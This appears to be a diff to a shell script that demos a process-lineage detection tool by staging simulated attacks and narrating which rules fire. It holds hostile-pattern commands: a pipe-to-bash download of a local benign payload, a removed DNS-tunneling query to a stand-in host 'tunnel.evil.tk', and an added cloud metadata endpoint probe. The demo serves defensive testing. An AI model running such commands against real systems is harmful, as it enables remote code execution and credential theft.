@@ -51,7 +51,7 @@ pause
 banner
 act "STAGE 1 — Supply-chain attack: 'curl | bash'"
 say  "An attacker gets a user to paste a one-liner from a forum."
-say  "Rule expected: #2001/#2002 Pipe Download Execute — ACTION: KILL"
+say  "Rule expected: #2001 Pipe Download Execute — ACTION: KILL"
 echo -e "${YEL}  payload server on 127.0.0.1:8099 (local, benign script)${NC}"
 ( cd "$WORK" && printf '#!/bin/sh\nid\nwhoami\nuname -a\n' > payload.sh && python3 -m http.server 8099 --bind 127.0.0.1 >/dev/null 2>&1 & )
 sleep 1
@@ -59,7 +59,7 @@ echo -e "\n${RED}\$ curl -s http://127.0.0.1:8099/payload.sh | bash${NC}"
 curl -s http://127.0.0.1:8099/payload.sh | bash
 sleep 2
 say  "→ The download pipeline was killed before the payload could run."
-say  "→ Watch the dashboard: CRITICAL badge, rule 2001/2002, lineage killed."
+say  "→ Watch the dashboard: CRITICAL event, rule 2001, lineage killed."
 pause
 
 # ─── STAGE 2 — Reverse shell ───
@@ -93,25 +93,24 @@ sleep 2
 say  "→ Killed. The obfuscation is irrelevant to lineage analysis."
 pause
 
-# ─── STAGE 5 — Covert channel (ALERT, not KILL — variety) ───
+# ─── STAGE 5 — Cloud metadata probe (ALERT, not KILL — variety) ───
 banner
-act "STAGE 5 — DNS tunneling attempt"
-say  "Rule #9003 — ACTION: ALERT (shows non-kill response classes too)"
-DNS=$(head -c 24 /dev/urandom | base64 | tr -d '=+/' | head -c 20)
-echo -e "\n${RED}\$ dig @127.0.0.1 ${DNS}.tunnel.evil.tk${NC}"
-timeout 3 dig @127.0.0.1 "${DNS}.tunnel.evil.tk" >/dev/null 2>&1 || true
+act "STAGE 5 — Cloud metadata endpoint probe"
+say  "Rule #6004 — ACTION: ALERT (shows the non-kill response class)"
+echo -e "\n${RED}\$ curl -s --max-time 2 http://169.254.169.254/latest/meta-data/${NC}"
+timeout 3 curl -s --max-time 2 http://169.254.169.254/latest/meta-data/ >/dev/null 2>&1 || true
 sleep 2
-say  "→ Logged as HIGH alert in the timeline with MITRE T1071.004."
+say  "→ Logged as a HIGH alert with MITRE T1552.005."
 pause
 
 # ─── Wrap-up ───
 banner
 echo -e "${GREEN}  DEMO SEQUENCE COMPLETE${NC}\n"
 say  "On the dashboard, walk through:"
-say  "  1. Timeline — every stage, color-coded, MITRE tags visible"
-say  "  2. Click a lineage → process tree + events + techniques"
-say  "  3. BLOCK a lineage → SIGKILL; re-run an attack → dead at exec"
-say  "  4. Mini metrics — event rate, kills over time"
+say  "  1. Event feed — every stage, severity, rule and lineage"
+say  "  2. Investigation view (I) — process tree, graph, MITRE techniques"
+say  "  3. Block a lineage → SIGKILL; re-run an attack → dead at exec"
+say  "  4. Reports — auto-generated incident Markdown for threat lineages"
 echo ""
 hub_curl "$HUB/api/v1/stats" | python3 -m json.tool | head -12
 echo ""
